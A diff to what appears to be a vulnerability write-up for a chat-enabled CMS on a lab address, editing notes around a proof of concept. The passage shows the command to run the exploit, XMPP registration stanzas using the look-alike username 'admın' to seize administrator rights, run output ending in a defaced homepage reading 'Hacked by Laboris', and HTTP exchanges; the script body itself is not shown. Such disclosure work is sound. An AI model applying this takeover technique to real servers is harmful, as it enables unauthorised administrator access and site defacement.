@@ -1603,9 +1603,9 @@ Save the complete script below as `poc/happycms_exploit.py` and run:
 python3 poc/happycms_exploit.py 192.168.247.128
 ```
 
-No prior admin password or SSH is supplied. The script generates the registration and new admin passwords and briefly keeps the registration password in a local temporary state file for retry. The delivered revision removes that file after a successful run. The recorded run used the prior revision differing only by that final state cleanup line. The delivered file, SHA-256 `9aae6794c1ab623622a0366bb1de4f560c8465d9fd2ae2c1a408e71d02363c0f`, passed `py_compile`; it was not rerun after that cleanup change.
+The script generates its own registration and new administrator passwords. It briefly stores the registration password in a local state file so a failed run can be retried. The recorded version differs from the script below only by the final state-file cleanup; the cleanup version passed `py_compile` but was not rerun end to end.
 
-**XMPP inputs derived from the script, not retained packet captures; password markers are redactions and make the text unreplayable:**
+**XMPP inputs constructed by the script** (passwords replaced with markers; not captured packets):
 
 ```xml
 <iq type="set" id="reg1"><query xmlns="jabber:iq:register"><username>admın</username><password>[REDACTED_RANDOM_PASSWORD]</password></query></iq>
@@ -1615,7 +1615,7 @@ No prior admin password or SSH is supplied. The script generates the registratio
 
 The second line describes the input to Base64, rather than the actual transmitted Base64 bytes. The script also binds resource `laboris`.
 
-**Preserved run record, 2026-11-28 05:22 UTC:** The unauthenticated homepage initially returned HTTP 200 without the marker. The script printed the following. One complete success is recorded; the total number of unrecorded attempts is unknown.
+**Run output:** The unauthenticated homepage initially returned HTTP 200 without the marker. The script then printed:
 
 ```txt
 Baseline: HTTP 200, marker absent
@@ -1626,15 +1626,15 @@ Baseline: HTTP 200, marker absent
 [5/5] Verified public homepage: http://192.168.247.128:9090/ -> Hacked by Laboris
 ```
 
-**Authentic unauthenticated access-control request and response** from `http-plugin-admin-noauth.raw`. Only the `JSESSIONID` value is replaced by `[REDACTED_JSESSIONID]`; the replacement changes its length and is not replayable, while other displayed fields are preserved:
+**Unauthenticated request to the plugin management page:** `JSESSIONID` has been redacted, so this cookie cannot be replayed as shown:
 
-```javascript
+```http
 GET /plugin-admin.jsp HTTP/1.1
 Host: 192.168.247.128:9090
 Connection: close
 ```
 
-```javascript
+```http
 HTTP/1.1 302 Found
 Date: Sat, 28 Nov 2026 05:37:22 GMT
 Content-Security-Policy: default-src 'self'; style-src 'self' 'unsafe-inline'; script-src 'self' 'unsafe-inline' 'unsafe-eval'; base-uri 'self'; form-action 'self'; img-src 'self' igniterealtime.org;
@@ -1648,15 +1648,15 @@ Connection: close
 
 **Verification note:** The original `POST /plugin-admin.jsp` that installed the plugin and its response were not captured. The `http_install` and `multipart` functions below show how the request fields and JAR were constructed; they are not a captured exchange.
 
-**Authentic independent unauthenticated public homepage request and response** from `http-public-homepage.raw`:
+**Independent request to the public homepage:**
 
-```javascript
+```http
 GET / HTTP/1.1
 Host: 192.168.247.128:9090
 Connection: close
 ```
 
-```javascript
+```http
 HTTP/1.1 200 OK
 Date: Sat, 28 Nov 2026 05:31:50 GMT
 Content-Security-Policy: default-src 'self'; style-src 'self' 'unsafe-inline'; script-src 'self' 'unsafe-inline' 'unsafe-eval'; base-uri 'self'; form-action 'self'; img-src 'self' igniterealtime.org;
@@ -1668,9 +1668,9 @@ Connection: close
 <!doctype html><html><body>Hacked by Laboris</body></html>
 ```
 
-This HTTP 200 body proves the page changed; it is distinct from the missing upload trigger capture. Secure behavior would reject `admın` as an authorization for `admin` so the later password change and plugin upload would never occur.
+The HTTP 200 response shows that the public page changed; it does not replace the missing plugin-upload capture.
 
-**Full Python PoC, identical to `poc/happycms_exploit.py`:**
+**Complete Python PoC:**
 
 ```py
 #!/usr/bin/env python3
